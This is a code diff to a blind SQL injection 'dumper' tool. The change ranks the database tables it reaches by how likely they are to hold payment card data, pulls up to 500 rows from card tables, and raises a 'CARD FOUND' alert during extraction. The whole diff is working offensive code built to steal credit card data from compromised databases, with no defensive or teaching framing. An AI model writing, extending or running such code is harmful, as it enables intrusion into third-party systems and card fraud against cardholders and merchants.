@@ -801,7 +801,25 @@ class BlindDumper:
                 row_count = await self._get_row_count(
                     extractor, sqli.dbms, table, db_name
                 )
-                extract_count = min(row_count, self.max_rows)
+                
+                # v11: Adaptive row limit based on card relevance score.
+                # High-value tables (cards, payments, orders) get 3x normal limit.
+                # Medium-value (credentials, config) get normal limit.
+                # Low-value (generic) get 0.5x limit.
+                _card_score = 0
+                if score_card_relevance is not None:
+                    try:
+                        _card_score = score_card_relevance(table, target_cols)
+                    except Exception:
+                        pass
+                if _card_score >= 8:
+                    _adaptive_max = min(self.max_rows * 3, 500)  # Card tables: up to 500 rows
+                elif _card_score >= 4:
+                    _adaptive_max = self.max_rows  # Standard limit for medium-value
+                else:
+                    _adaptive_max = max(self.max_rows // 2, 20)  # Low-value: halved
+                
+                extract_count = min(row_count, _adaptive_max)
                 
                 if extract_count == 0:
                     continue
@@ -822,8 +840,20 @@ class BlindDumper:
                     result.stats.rows_extracted += len(rows)
                     
                     # Categorize rows
+                    _cards_before = len(result.card_data)
                     for row in rows:
                         self._categorize_row(row, result)
+
+                    # v10: Early card-found fast alert during blind extraction
+                    _new_cards = len(result.card_data) - _cards_before
+                    if _new_cards > 0 and progress_callback:
+                        try:
+                            await progress_callback(
+                                f"💳 CARD FOUND: {_new_cards} card(s) in {table} "
+                                f"({len(rows)} rows) — extraction continuing..."
+                            )
+                        except Exception:
+                            pass
                     
                     logger.info(f"  Extracted {len(rows)} rows from {table}")
                 
